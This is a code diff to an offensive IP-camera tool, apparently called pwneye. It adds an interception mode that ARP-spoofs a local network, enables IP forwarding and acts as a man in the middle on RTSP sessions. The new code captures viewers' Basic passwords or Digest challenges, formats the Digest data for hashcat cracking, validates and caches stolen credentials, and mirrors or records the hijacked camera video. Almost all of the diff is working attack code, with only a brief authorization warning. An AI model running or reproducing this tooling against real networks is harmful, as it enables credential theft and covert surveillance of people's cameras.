@@ -1,4 +1,6 @@
 import argparse
+import json
+import os
 import queue
 import re
 import subprocess
@@ -6,7 +8,10 @@ import tempfile
 import threading
 import time
 import traceback
+from dataclasses import replace
 from pathlib import Path
+
+from rich.markup import escape
 
 from pwneye.core import bootstrap
 
@@ -27,6 +32,8 @@ from pwneye.core.storage.media import (
 )
 from pwneye.core.storage import onvif as onvifdata
 from pwneye.core.storage import rtsp as rtspdata
+from pwneye.core.utils.hashcat import build_hashcat_digest_line
+from pwneye.core.utils.ownership import chown_runtime_path, ensure_runtime_directory
 
 ONVIF_SCOPE_PREFIX = "onvif://www.onvif.org/"
 RTSP_CHANNEL_SELECT_PROMPT = "Select channel (CTRL-C to exit)"
@@ -52,6 +59,9 @@ def run(args: argparse.Namespace, tui: TUI) -> ExitCode:
 
     if args.list_vendors:
         return _list_supported_rtsp_vendors(tui)
+
+    if args.intercept:
+        return _run_rtsp_interception(args, tui)
 
     if args.discover is not None:
         return _run_onvif_discovery(args, tui)
@@ -343,6 +353,23 @@ def _initialize_environment(args: argparse.Namespace, tui: TUI) -> Result:
     if args.move is not None and args.shell:
         tui.error("Cannot use --move together with --shell")
         return Result(ok=False, exit_code=ExitCode.FAILURE)
+    if args.intercept:
+        forbidden_intercept_options = (
+            ("--banner", args.banner),
+            ("--reboot", args.reboot),
+            ("--reset", args.reset),
+            ("--deface", args.deface is not None),
+            ("--undeface", args.undeface),
+            ("--shell", args.shell),
+            ("--move", args.move is not None),
+        )
+        for option_name, enabled in forbidden_intercept_options:
+            if enabled:
+                tui.error(
+                    "Cannot use --intercept together with {option}",
+                    option=option_name,
+                )
+                return Result(ok=False, exit_code=ExitCode.FAILURE)
     first_run = bootstrap.is_first_run()
     if first_run:
         tui.info("First execution detected, initializing pwneye...")
@@ -382,7 +409,12 @@ def _initialize_environment(args: argparse.Namespace, tui: TUI) -> Result:
         or args.shell
         or args.move is not None
     )
-    if args.discover is None and not args.skip_rtsp and not onvif_only_action:
+    if args.intercept:
+        if args.record is not None or args.snapshot is not None or not args.no_video:
+            dependencies.append("ffmpeg")
+        if args.legacy and not args.no_video:
+            dependencies.append("ffplay")
+    elif args.discover is None and not args.skip_rtsp and not onvif_only_action:
         dependencies = ["ffprobe"]
 
         if (
@@ -409,7 +441,7 @@ def _initialize_environment(args: argparse.Namespace, tui: TUI) -> Result:
 
     onvif_kb, rtsp_kb = None, None
 
-    if not args.skip_onvif or args.discover is not None:
+    if not args.intercept and (not args.skip_onvif or args.discover is not None):
         try:
             onvif_kb = onvifdata.load_knowledge_base()
         except Exception as exc:
@@ -419,7 +451,7 @@ def _initialize_environment(args: argparse.Namespace, tui: TUI) -> Result:
                 tui.warning("Unable to load ONVIF knowledge base. ONVIF testing will be skipped.")
                 args.skip_onvif = True
 
-    if not args.skip_rtsp:
+    if args.intercept or not args.skip_rtsp:
         try:
             rtsp_kb = rtspdata.load_knowledge_base()
         except Exception as exc:
@@ -431,7 +463,7 @@ def _initialize_environment(args: argparse.Namespace, tui: TUI) -> Result:
     if args.list_vendors:
         return Result(ok=True, exit_code=ExitCode.SUCCESS)
 
-    if not args.skip_rtsp and args.vendor:
+    if not args.intercept and not args.skip_rtsp and args.vendor:
         if not rtspdata.is_vendor_in_db(args.vendor, rtsp_kb):
             tui.warning(
                 "The specified RTSP vendor was not found in the knowledge base: {vendor}",
@@ -459,6 +491,656 @@ def _list_supported_rtsp_vendors(tui: TUI) -> ExitCode:
 
     tui.success("Loaded {count} RTSP vendor(s) from the knowledge base", count=len(vendors))
     tui.block(vendors)
+    return ExitCode.SUCCESS
+
+
+def _intercepted_credentials_attempt(
+    event: dict,
+    args: argparse.Namespace,
+) -> RtspAttempt:
+    url = str(event.get("url") or "")
+    parsed = rtsp.parse_rtsp_url(url)
+    host = parsed["host"] or str(event.get("camera_ip") or args.target)
+    port = int(parsed["port"] or event.get("port") or 554)
+    path = parsed["path"] or "/"
+    username = str(event.get("username", ""))
+    password = str(event.get("password", ""))
+    attempt_url = rtsp.build_rtsp_url(
+        host=host,
+        port=port,
+        path=path,
+        username=username,
+        password=password,
+        use_tcp=args.protocol == "tcp",
+    )
+    return RtspAttempt(
+        host=host,
+        port=port,
+        path=path,
+        username=username,
+        password=password,
+        protocol=args.protocol,
+        url=attempt_url,
+    )
+
+
+def _display_captured_credentials(event: dict, tui: TUI) -> None:
+    """
+    Print captured RTSP Basic credentials or Digest challenge material and exit.
+    """
+    tui.success("RTSP credentials captured")
+    if event.get("source") == "basic":
+        block = {
+            "Scheme": "Basic",
+            "Viewer": event.get("viewer_ip") or "(unknown)",
+            "Camera": event.get("camera_ip") or "(unknown)",
+            "URL": event.get("url") or "(unknown)",
+            "Username": event.get("username", ""),
+            "Password": event.get("password", ""),
+        }
+        if event.get("raw"):
+            block["Authorization"] = event["raw"]
+    else:
+        block = {
+            "Scheme": "Digest",
+            "Viewer": event.get("viewer_ip") or "(unknown)",
+            "Camera": event.get("camera_ip") or "(unknown)",
+            "URL": event.get("url") or "(unknown)",
+            "Method": event.get("method") or "(unknown)",
+            "Username": event.get("username", ""),
+            "Realm": event.get("realm", ""),
+            "Nonce": event.get("nonce", ""),
+            "URI": event.get("uri", ""),
+            "Response": event.get("response", ""),
+            "Algorithm": event.get("algorithm") or "MD5",
+            "QOP": event.get("qop") or "(none)",
+            "NC": event.get("nc") or "(none)",
+            "CNonce": event.get("cnonce") or "(none)",
+        }
+        if event.get("raw"):
+            block["Authorization"] = event["raw"]
+        hashcat_line = build_hashcat_digest_line(
+            username=str(event.get("username", "")),
+            realm=str(event.get("realm", "")),
+            nonce=str(event.get("nonce", "")),
+            method=str(event.get("method", "")),
+            uri=str(event.get("uri", "")),
+            response=str(event.get("response", "")),
+            qop=event.get("qop"),
+            nc=event.get("nc"),
+            cnonce=event.get("cnonce"),
+            algorithm=str(event.get("algorithm") or "MD5"),
+        )
+        if hashcat_line:
+            block["Hashcat"] = f"[yellow]{escape(hashcat_line)}[/]"
+    tui.block(block, soft_wrap=True)
+
+
+def _prepare_mirror_aux_sources(
+    interceptor,
+    event: dict,
+    *,
+    snapshot_count: int = 0,
+    include_record: bool = False,
+) -> tuple[dict, str | None]:
+    """
+    Create independent local sinks for viewer-side snapshot/recording actions.
+    """
+    sources: dict = {"snapshot": [], "record": None}
+    session_key = event.get("session_key")
+    if not session_key:
+        return sources, None
+
+    for index in range(max(0, snapshot_count)):
+        path = interceptor.create_consumer_source(tuple(session_key), f"snapshot{index}")
+        if path:
+            sources["snapshot"].append(path)
+
+    if include_record:
+        record_path = interceptor.create_consumer_source(tuple(session_key), "record")
+        sources["record"] = record_path
+
+    sdp_path = event.get("sdp_path")
+    if not sdp_path:
+        return sources, None
+
+    sidecar_path = f"{sdp_path}.sources.json"
+    try:
+        Path(sidecar_path).write_text(
+            json.dumps(sources),
+            encoding="utf-8",
+        )
+    except OSError:
+        return sources, None
+    return sources, sidecar_path
+
+
+def _run_intercepted_mirror_viewer(
+    attempt: RtspAttempt,
+    args: argparse.Namespace,
+    tui: TUI,
+    status_message: str,
+) -> bool:
+    """
+    Open a mirrored local SDP stream while ARP interception stays active.
+    """
+    if args.legacy:
+        tui.info("Opening live preview with ffplay...")
+        tui.start_live(status_message)
+        try:
+            subprocess.run(
+                _build_ffplay_cmd(attempt),
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+                check=False,
+            )
+        finally:
+            tui.stop_live()
+        return True
+
+    tui.info("Opening live preview in the dedicated client...")
+    tui.start_live(status_message)
+    process, viewer_stderr, detail = viewer.open_preview_managed(
+        [attempt],
+        onvif_context=None,
+        launch_options=ViewerLaunchOptions(allow_recording=args.record is None),
+    )
+    if process is None:
+        tui.stop_live()
+        if detail:
+            tui.error("Unable to open the live preview ({detail})", detail=detail)
+        else:
+            tui.error("Unable to open the live preview")
+        return False
+
+    try:
+        process.wait()
+    except KeyboardInterrupt:
+        _terminate_process(process)
+        raise
+    finally:
+        if viewer_stderr is not None:
+            viewer_stderr.unlink(missing_ok=True)
+        tui.stop_live()
+    return True
+
+
+def _run_rtsp_interception(
+    args: argparse.Namespace,
+    tui: TUI,
+) -> ExitCode:
+    """
+    Intercept live RTSP traffic via ARP spoofing and open viewable streams.
+    """
+    from pwneye.core.network import arp as arpnet
+    from pwneye.core.network import rtsp_mitm
+
+    try:
+        arpnet.check_privileges()
+    except arpnet.ArpError as exc:
+        tui.error("{reason}", reason=str(exc))
+        return ExitCode.FAILURE
+
+    try:
+        camera_ip = arpnet.resolve_ipv4(args.target)
+        viewer_ip = None if args.viewer == "*" else arpnet.resolve_ipv4(args.viewer)
+        if viewer_ip is not None and viewer_ip == camera_ip:
+            tui.error("The camera and viewer IP addresses must be different")
+            return ExitCode.FAILURE
+    except arpnet.ArpError as exc:
+        tui.error("{reason}", reason=str(exc))
+        return ExitCode.FAILURE
+
+    try:
+        interfaces = arpnet.resolve_interfaces(args.interface, camera_ip)
+    except arpnet.ArpError as exc:
+        tui.error("{reason}", reason=str(exc))
+        return ExitCode.FAILURE
+
+    camera_interface = arpnet.find_interface_for_ip(interfaces, camera_ip)
+    if camera_interface is None:
+        tui.error(
+            "The target {target} is not on-link on the selected interface(s)",
+            target=camera_ip,
+        )
+        return ExitCode.FAILURE
+
+    if viewer_ip is not None:
+        if arpnet.find_interface_for_ip([camera_interface], viewer_ip) is None:
+            tui.error(
+                "The viewer {viewer} is not on the same subnet as the camera {camera}",
+                viewer=viewer_ip,
+                camera=camera_ip,
+            )
+            return ExitCode.FAILURE
+
+    viewer_label = viewer_ip if viewer_ip is not None else "*"
+    interface_names = ", ".join(interface.name for interface in interfaces)
+    tui.warning(
+        "RTSP interception manipulates ARP caches on the local network. "
+        "Use it only against networks you are authorized to test"
+    )
+    if not tui.confirm(
+        "Do you want to start RTSP interception on {interfaces} "
+        "(camera {camera}, viewer {viewer})?".format(
+            interfaces=interface_names,
+            camera=camera_ip,
+            viewer=viewer_label,
+        ),
+        default=False,
+    ):
+        tui.info("RTSP interception aborted at user request")
+        return ExitCode.USER_ABORT
+
+    events: queue.Queue = queue.Queue()
+    host_macs: dict[str, str] = {}
+    spoofer = None
+    forwarding_state = None
+    interceptor = None
+    locked_viewer = viewer_ip
+    credentials_attempt: RtspAttempt | None = None
+    spoofing_started = False
+    aux_sidecar_path: str | None = None
+    announced_pairs: set[tuple[str, str]] = set()
+    captured_seen: set[tuple[str, ...]] = set()
+
+    def on_new_host(host_ip: str, host_mac: str) -> None:
+        host_macs[host_ip] = host_mac
+        events.put({"type": "host", "ip": host_ip, "mac": host_mac})
+
+    def focus_on_viewer(selected_viewer: str) -> None:
+        nonlocal locked_viewer
+        if not selected_viewer or locked_viewer is not None or spoofer is None:
+            return
+        tui.warning(
+            "RTSP traffic detected from viewer {viewer}; "
+            "focusing ARP interception on that host",
+            viewer=selected_viewer,
+        )
+        try:
+            viewer_mac = host_macs.get(selected_viewer) or arpnet.resolve_mac(
+                interface,
+                selected_viewer,
+            )
+            host_macs[selected_viewer] = viewer_mac
+            pair_entries = arpnet.build_pair_entries(
+                interfaces,
+                camera_ip,
+                camera_mac,
+                selected_viewer,
+                viewer_mac,
+            )
+            spoofer.stop_watcher()
+            spoofer.set_entries(pair_entries)
+        except arpnet.ArpError as exc:
+            tui.warning("{reason}", reason=str(exc))
+        locked_viewer = selected_viewer
+
+    try:
+        interface = camera_interface
+        discovered_hosts: dict[str, str] = {}
+
+        def scan_hosts(timeout: float = 1.5) -> dict[str, str]:
+            if not discovered_hosts:
+                try:
+                    discovered_hosts.update(
+                        arpnet.discover_hosts(interface, timeout=timeout)
+                    )
+                except arpnet.ArpError:
+                    pass
+            return discovered_hosts
+
+        def resolve_host_mac(ip: str) -> str:
+            try:
+                return arpnet.resolve_mac(interface, ip)
+            except arpnet.ArpError as exc:
+                mac = scan_hosts(2.0).get(ip)
+                if mac:
+                    return mac
+                raise exc
+
+        spoofer = arpnet.ArpSpoofer(
+            interfaces,
+            on_new_host=on_new_host if viewer_ip is None else None,
+        )
+
+        if viewer_ip is not None:
+            try:
+                camera_mac = resolve_host_mac(camera_ip)
+                viewer_mac = resolve_host_mac(viewer_ip)
+                entries = arpnet.build_pair_entries(
+                    interfaces,
+                    camera_ip,
+                    camera_mac,
+                    viewer_ip,
+                    viewer_mac,
+                )
+            except arpnet.ArpError as exc:
+                tui.error("{reason}", reason=str(exc))
+                return ExitCode.FAILURE
+            host_macs[viewer_ip] = viewer_mac
+            host_macs[camera_ip] = camera_mac
+            spoofer.set_entries(entries)
+        else:
+            tui.info("Scanning the local network for live hosts...")
+            try:
+                hosts = arpnet.discover_hosts(interface)
+            except arpnet.ArpError as exc:
+                tui.warning("{reason}", reason=str(exc))
+                hosts = {}
+            discovered_hosts.update(hosts)
+            camera_mac = hosts.get(camera_ip)
+            if camera_mac is None:
+                try:
+                    camera_mac = arpnet.resolve_mac(interface, camera_ip)
+                except arpnet.ArpError as exc:
+                    tui.error("{reason}", reason=str(exc))
+                    return ExitCode.FAILURE
+            host_macs.update(hosts)
+            host_macs[camera_ip] = camera_mac
+            entries = arpnet.build_all_viewer_entries(
+                interface,
+                camera_ip,
+                camera_mac,
+                hosts,
+            )
+            spoofer.set_entries(entries)
+            tui.info2(
+                "Discovered {count} live host(s) on {interface}",
+                count=len(hosts),
+                interface=interface.name,
+            )
+
+        try:
+            tui.info("Enabling IPv4 forwarding...")
+            forwarding_state = arpnet.enable_ip_forwarding()
+        except arpnet.ArpError as exc:
+            tui.error("{reason}", reason=str(exc))
+            return ExitCode.FAILURE
+        tui.info("Starting ARP spoofing on {interfaces}...", interfaces=interface_names)
+        spoofer.start()
+        spoofing_started = True
+        try:
+            if viewer_ip is None:
+                spoofer.start_watcher(camera_ip, camera_mac)
+            else:
+                spoofer.start_watcher(
+                    camera_ip,
+                    camera_mac,
+                    viewer_ip=viewer_ip,
+                    viewer_mac=host_macs.get(viewer_ip),
+                )
+        except arpnet.ArpError as exc:
+            tui.warning("{reason}", reason=str(exc))
+
+        interceptor = rtsp_mitm.RtspInterceptor(
+            interface_names=[item.name for item in interfaces],
+            camera_ip=camera_ip,
+            viewer_ip=locked_viewer,
+            local_subnet=camera_interface.subnet,
+            events=events,
+        )
+        try:
+            interceptor.start()
+        except rtsp_mitm.RtspMitmError as exc:
+            tui.error("{reason}", reason=str(exc))
+            return ExitCode.FAILURE
+
+        live_message = (
+            "ARP spoofing on {interfaces} - waiting for RTSP traffic "
+            "(CTRL-C to stop)...".format(interfaces=interface_names)
+        )
+        tui.start_live(live_message)
+
+        last_host_scan = time.monotonic()
+        last_live_update = 0.0
+        session_count = 0
+
+        while True:
+            now = time.monotonic()
+            if (
+                viewer_ip is None
+                and locked_viewer is None
+                and now - last_host_scan >= 5.0
+            ):
+                last_host_scan = now
+                try:
+                    hosts = arpnet.discover_hosts(interface, timeout=1.0)
+                except arpnet.ArpError:
+                    hosts = {}
+                if hosts:
+                    host_macs.update(hosts)
+                    entries = arpnet.build_all_viewer_entries(
+                        interface,
+                        camera_ip,
+                        camera_mac,
+                        hosts,
+                    )
+                    spoofer.add_entries(entries)
+
+            if now - last_live_update >= 0.3:
+                last_live_update = now
+                prefix = (
+                    f"ARP spoofing on {interface_names} (viewer {locked_viewer or '*'}) - "
+                    f"{len(host_macs)} host(s), {session_count} RTSP session(s) detected "
+                    "- CTRL-C to stop..."
+                )
+                tui.update_live(prefix)
+
+            try:
+                event = events.get(timeout=0.2)
+            except queue.Empty:
+                continue
+
+            event_type = event.get("type")
+            if event_type == "host":
+                continue
+            if event_type == "session":
+                client_label = str(event.get("client_ip") or "")
+                camera_label = str(event.get("camera_ip") or camera_ip)
+                pair = (client_label, camera_label)
+                if pair not in announced_pairs:
+                    announced_pairs.add(pair)
+                    session_count += 1
+                    tui.info2(
+                        "Observed RTSP traffic between {client} and {camera}",
+                        client=client_label,
+                        camera=camera_label,
+                    )
+                if viewer_ip is None and locked_viewer is None and client_label:
+                    focus_on_viewer(client_label)
+                continue
+            if event_type == "digest_captured":
+                if args.capture_creds:
+                    signature = (
+                        "digest",
+                        str(event.get("username", "")),
+                        str(event.get("realm", "")),
+                        str(event.get("nonce", "")),
+                    )
+                    if signature not in captured_seen:
+                        captured_seen.add(signature)
+                        tui.stop_live()
+                        _display_captured_credentials(event, tui)
+                        tui.start_live(live_message)
+                continue
+            if event_type == "warning":
+                tui.warning("{reason}", reason=str(event.get("message", "")))
+                continue
+            if event_type == "credentials":
+                if args.mirror:
+                    continue
+                if args.capture_creds:
+                    signature = (
+                        "basic",
+                        str(event.get("username", "")),
+                        str(event.get("password", "")),
+                    )
+                    if signature not in captured_seen:
+                        captured_seen.add(signature)
+                        tui.stop_live()
+                        _display_captured_credentials(event, tui)
+                        tui.start_live(live_message)
+                    continue
+                attempt = _intercepted_credentials_attempt(event, args)
+                source = str(event.get("source") or "unknown")
+                tui.info("Validating captured RTSP credentials...")
+                try:
+                    result = rtsp.probe_rtsp_url(attempt.url, timeout=args.timeout)
+                except Exception:
+                    result = None
+                if result is None or not result.stream_available:
+                    tui.warning("Captured RTSP credentials did not validate against the target")
+                    continue
+
+                tui.stop_live()
+                tui.success(
+                    "RTSP credentials recovered from {source} authentication",
+                    source=source,
+                )
+                tui.success("Working RTSP stream discovered")
+                tui.block({
+                    "URL": attempt.url,
+                    "Protocol": attempt.protocol,
+                    "Username": attempt.username,
+                    "Password": attempt.password,
+                    "Status": f"{result.status_code} {result.reason}".strip(),
+                    "Auth": result.auth_scheme or "none",
+                })
+                credentials_attempt = attempt
+                break
+
+            if event_type == "stream":
+                if args.capture_creds:
+                    continue
+                if viewer_ip is None and locked_viewer is None:
+                    focus_on_viewer(str(event.get("viewer_ip") or ""))
+
+                tui.stop_live()
+                tui.success("Working RTSP stream discovered")
+                tui.block({
+                    "Camera": camera_ip,
+                    "Viewer": event.get("viewer_ip") or "*",
+                    "Transport": event.get("transport") or "unknown",
+                    "Codec": event.get("codec") or "unknown",
+                    "Source": "intercepted RTSP session",
+                })
+
+                sdp_path = str(event.get("sdp_path") or "")
+                attempt = RtspAttempt(
+                    host=camera_ip,
+                    port=int(event.get("camera_port") or 554),
+                    path="/",
+                    username="",
+                    password="",
+                    protocol="udp",
+                    url=sdp_path,
+                    input_kind="sdp",
+                )
+
+                if args.no_video and args.record is None and args.snapshot is None:
+                    tui.info("Skipping live preview due to --no-video")
+                    return ExitCode.SUCCESS
+
+                if args.record is not None and args.no_video:
+                    _record_rtsp_stream(attempt, args, tui)
+                    return ExitCode.SUCCESS
+
+                if args.snapshot is not None and args.no_video:
+                    _capture_rtsp_snapshot(attempt, args, tui)
+                    return ExitCode.SUCCESS
+
+                if args.record is not None and not args.no_video:
+                    sources, aux_sidecar_path = _prepare_mirror_aux_sources(
+                        interceptor,
+                        event,
+                        snapshot_count=2,
+                        include_record=True,
+                    )
+                    recording_attempt = attempt
+                    if sources.get("record"):
+                        recording_attempt = replace(attempt, url=sources["record"])
+                    _preview_and_record_rtsp_stream(
+                        attempt,
+                        args,
+                        tui,
+                        onvif_credentials=None,
+                        recording_attempt=recording_attempt,
+                    )
+                    return ExitCode.SUCCESS
+
+                if args.snapshot is not None and not args.no_video:
+                    _capture_rtsp_snapshot(attempt, args, tui)
+
+                _sources, aux_sidecar_path = _prepare_mirror_aux_sources(
+                    interceptor,
+                    event,
+                    snapshot_count=2,
+                    include_record=args.record is None,
+                )
+                status_message = (
+                    f"Interception active on {interface_names} - "
+                    "close the viewer to stop..."
+                )
+                opened = _run_intercepted_mirror_viewer(
+                    attempt,
+                    args,
+                    tui,
+                    status_message,
+                )
+                if not opened:
+                    return ExitCode.FAILURE
+                tui.info("Intercepted RTSP session closed")
+                return ExitCode.SUCCESS
+
+    except KeyboardInterrupt:
+        tui.interrupted()
+        raise
+    finally:
+        tui.stop_live()
+        if spoofing_started:
+            tui.warning("Restoring ARP tables and IPv4 forwarding...")
+        if interceptor is not None:
+            try:
+                interceptor.shutdown()
+            except Exception:
+                pass
+        if spoofer is not None:
+            try:
+                spoofer.restore_all()
+            except Exception:
+                pass
+        if aux_sidecar_path is not None:
+            try:
+                Path(aux_sidecar_path).unlink(missing_ok=True)
+            except OSError:
+                pass
+        if forwarding_state is not None:
+            arpnet.restore_ip_forwarding(forwarding_state)
+        if spoofing_started:
+            tui.info("ARP tables and IPv4 forwarding restored")
+
+    if credentials_attempt is not None:
+        if not args.no_cache:
+            cachedata.upsert_rtsp_success(
+                args.target,
+                port=credentials_attempt.port,
+                username=credentials_attempt.username,
+                password=credentials_attempt.password,
+                path=credentials_attempt.path,
+                protocol=credentials_attempt.protocol,
+                url=credentials_attempt.url,
+            )
+            tui.info2("Saved RTSP credentials to cache")
+        _handle_rtsp_stream(
+            credentials_attempt,
+            args,
+            tui,
+            onvif_credentials=None,
+            warn_rtsp_instability=False,
+        )
+        return ExitCode.SUCCESS
+
     return ExitCode.SUCCESS
 
 
@@ -3245,13 +3927,24 @@ def _build_ffmpeg_capture_cmd(
     """
     Build the ffmpeg command used to capture an RTSP stream to a tolerant container.
     """
-    return [
+    cmd = [
         "ffmpeg",
         "-nostats",
         "-loglevel", "error",
-        "-rtsp_transport", attempt.protocol,
-        "-analyzeduration", "10M",
-        "-probesize", "10M",
+    ]
+    if attempt.input_kind == "sdp":
+        cmd.extend([
+            "-protocol_whitelist", "file,udp,rtp",
+            "-analyzeduration", "300000",
+            "-probesize", "65536",
+        ])
+    else:
+        cmd.extend([
+            "-rtsp_transport", attempt.protocol,
+            "-analyzeduration", "10M",
+            "-probesize", "10M",
+        ])
+    cmd.extend([
         "-y",
         "-i", attempt.url,
         "-map", "0:v:0",
@@ -3259,7 +3952,8 @@ def _build_ffmpeg_capture_cmd(
         "-c", "copy",
         "-f", "matroska",
         str(temp_path),
-    ]
+    ])
+    return cmd
 
 def _build_ffmpeg_finalize_cmd(
     temp_path: Path,
@@ -3313,14 +4007,27 @@ def _build_ffplay_cmd(attempt: RtspAttempt) -> list[str]:
     """
     Build the ffplay command used for live preview.
     """
-    return [
+    cmd = [
         "ffplay",
         "-loglevel", "quiet",
-        "-rtsp_transport", attempt.protocol,
-        "-fflags", "nobuffer",
-        "-flags", "low_delay",
-        "-i", attempt.url,
     ]
+    if attempt.input_kind == "sdp":
+        cmd.extend([
+            "-protocol_whitelist", "file,udp,rtp",
+            "-analyzeduration", "300000",
+            "-probesize", "65536",
+            "-flags", "low_delay",
+        ])
+    else:
+        cmd.extend([
+            "-rtsp_transport", attempt.protocol,
+            "-fflags", "nobuffer",
+            "-flags", "low_delay",
+        ])
+    cmd.extend([
+        "-i", attempt.url,
+    ])
+    return cmd
 
 def _launch_ffplay_preview(attempt: RtspAttempt) -> tuple[bool, str | None]:
     """
@@ -3492,16 +4199,30 @@ def _build_ffmpeg_snapshot_cmd(
     """
     Build the ffmpeg command used to capture a single snapshot from an RTSP stream.
     """
-    return [
+    cmd = [
         "ffmpeg",
         "-nostats",
         "-hide_banner",
         "-loglevel",
         "error",
-        "-rtsp_transport",
-        attempt.protocol,
-        "-timeout",
-        "10000000",
+    ]
+    if attempt.input_kind == "sdp":
+        cmd.extend([
+            "-protocol_whitelist",
+            "file,udp,rtp",
+            "-analyzeduration",
+            "300000",
+            "-probesize",
+            "65536",
+        ])
+    else:
+        cmd.extend([
+            "-rtsp_transport",
+            attempt.protocol,
+            "-timeout",
+            "10000000",
+        ])
+    cmd.extend([
         "-i",
         attempt.url,
         "-map",
@@ -3512,7 +4233,8 @@ def _build_ffmpeg_snapshot_cmd(
         "2",
         "-y",
         str(output_path),
-    ]
+    ])
+    return cmd
 
 def _finalize_recording_to_mp4(
     temp_path: Path,
@@ -3553,6 +4275,7 @@ def _finalize_recording_to_mp4(
 
         try:
             if result.returncode == 0 and output_path.exists() and output_path.stat().st_size > 0:
+                chown_runtime_path(output_path)
                 return None
 
             last_error = _read_process_error(stderr_path) or _read_process_log(stderr_path) or "unable to finalize MP4"
@@ -3581,7 +4304,7 @@ def _capture_rtsp_snapshot(attempt: RtspAttempt, args: argparse.Namespace, tui: 
     Capture a single snapshot from a valid RTSP stream using ffmpeg.
     """
     output_path, conflicting_path = resolve_snapshot_path_with_notice(args.snapshot, args.target)
-    output_path.parent.mkdir(parents=True, exist_ok=True)
+    ensure_runtime_directory(output_path.parent)
 
     if conflicting_path is not None:
         tui.warning(
@@ -3604,6 +4327,7 @@ def _capture_rtsp_snapshot(attempt: RtspAttempt, args: argparse.Namespace, tui: 
             )
 
         if result.returncode == 0 and output_path.exists() and output_path.stat().st_size > 0:
+            chown_runtime_path(output_path)
             tui.success("Snapshot saved to {path}", path=output_path)
             return
 
@@ -3623,8 +4347,9 @@ def _record_rtsp_stream(attempt: RtspAttempt, args: argparse.Namespace, tui: TUI
     Record a valid RTSP stream to disk using ffmpeg.
     """
     output_path, conflicting_path = resolve_recording_path_with_notice(args.record, args.target)
-    output_path.parent.mkdir(parents=True, exist_ok=True)
+    ensure_runtime_directory(output_path.parent)
     temp_path = _build_temp_recording_path(output_path)
+    chown_runtime_path(temp_path)
 
     if conflicting_path is not None:
         tui.warning(
@@ -3833,13 +4558,16 @@ def _preview_and_record_rtsp_stream(
     args: argparse.Namespace,
     tui: TUI,
     onvif_credentials: tuple[str, str] | None = None,
+    recording_attempt: RtspAttempt | None = None,
 ) -> None:
     """
     Open the live preview while recording the RTSP stream in background.
     """
+    capture_attempt = recording_attempt or attempt
     output_path, conflicting_path = resolve_recording_path_with_notice(args.record, args.target)
-    output_path.parent.mkdir(parents=True, exist_ok=True)
+    ensure_runtime_directory(output_path.parent)
     temp_path = _build_temp_recording_path(output_path)
+    chown_runtime_path(temp_path)
 
     if conflicting_path is not None:
         tui.warning(
@@ -3854,7 +4582,7 @@ def _preview_and_record_rtsp_stream(
 
     try:
         stderr_path = Path(tempfile.mkstemp(prefix="pwneye-ffmpeg-capture-", suffix=".log")[1])
-        recorder = _start_ffmpeg_capture(attempt, temp_path, stderr_path)
+        recorder = _start_ffmpeg_capture(capture_attempt, temp_path, stderr_path)
 
         if args.legacy:
             tui.info("Opening live preview with ffplay...")
